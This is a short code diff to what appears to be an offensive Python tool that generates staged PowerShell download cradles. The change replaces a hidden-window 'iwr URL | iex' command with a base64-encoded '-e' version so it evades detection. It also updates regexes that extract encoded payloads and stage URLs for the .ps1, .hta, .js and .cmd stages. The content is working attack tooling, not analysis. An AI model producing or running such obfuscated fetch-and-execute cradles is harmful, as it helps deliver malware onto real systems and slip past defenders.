@@ -476,10 +476,9 @@ def _apply_cradle_evasion():
             download_url = url.replace('stage1.ps1', 'stage0.ps1')
         else:
             download_url = url
-        new_line = (
-            'let PAYLOAD_COMMAND = '
-            f'`powershell -w hidden -c "iwr {download_url} -useb | iex"`;'
-        )
+        cmd = f'iex(iwr {download_url})'
+        enc = base64.b64encode(cmd.encode('utf-16-le')).decode()
+        new_line = f'let PAYLOAD_COMMAND = `powershell -w 1 -e {enc}`;'
     elif _weapon_flags['lolbin']:
         _remove_loader_js()
         _remove_run_cmd()
@@ -711,7 +710,7 @@ _STAGE0_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage0\.ps1)""")
 _STAGE1_HTA_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage1\.hta)""")
 _LOADER_JS_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/loader\.js)""")
 _RUN_CMD_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/run\.cmd)""")
-_ENC_PAYLOAD_RE = re.compile(r'-enc\s+([A-Za-z0-9+/=]+)')
+_ENC_PAYLOAD_RE = re.compile(r'-e(?:nc)?\s+([A-Za-z0-9+/=]+)')
 
 
 def _current_stage1_url(cradle_text):
@@ -738,6 +737,9 @@ def _current_stage1_url(cradle_text):
             url_m = _STAGE1_URL_RE.search(decoded)
             if url_m:
                 return url_m.group(1)
+            url_m = _STAGE0_URL_RE.search(decoded)
+            if url_m:
+                return url_m.group(1).replace('stage0.ps1', 'stage1.ps1')
         except Exception:
             pass
     return None
